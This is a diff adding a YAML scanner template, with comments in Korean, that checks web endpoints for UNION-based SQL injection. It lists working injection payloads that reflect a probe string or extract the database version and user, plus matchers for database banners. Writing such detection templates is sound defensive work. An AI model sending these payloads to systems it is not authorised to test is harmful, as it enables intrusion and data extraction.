@@ -1,0 +1,42 @@
+id: sqli-union-extract
+
+info:
+  name: 'UNION-Based SQL Injection — Data Extraction'
+  severity: 'critical'
+  description: |
+    UNION SELECT를 이용해 DB 버전·사용자·스키마 정보 추출 가능성 탐지.
+    응답에 식별자 문자열('sqli-probe')이 반사되면 취약.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "-1 UNION SELECT 'sqli-probe',NULL--"
+  - "-1 UNION SELECT NULL,'sqli-probe'--"
+  - "-1 UNION SELECT 'sqli-probe',NULL,NULL--"
+  - "-1 UNION SELECT NULL,'sqli-probe',NULL--"
+  - "-1 UNION SELECT NULL,NULL,'sqli-probe'--"
+  - "-1 UNION ALL SELECT 'sqli-probe',NULL,NULL--"
+  # DB 버전 추출 시도
+  - "-1 UNION SELECT version(),NULL--"
+  - "-1 UNION SELECT @@version,NULL--"
+  - "-1 UNION SELECT user(),NULL--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'sqli-probe'         # 주입 식별자 반사
+      - 'mysql'
+      - 'mariadb'
+      - 'postgresql'
+      - 'microsoft sql'
+
+  - type: regex
+    regex:
+      - '\d+\.\d+\.\d+.*mysql'         # MySQL 버전 형식
+      - '\d+\.\d+\.\d+.*MariaDB'
+      - 'Microsoft SQL Server \d{4}'
+      - 'PostgreSQL \d+\.\d+'
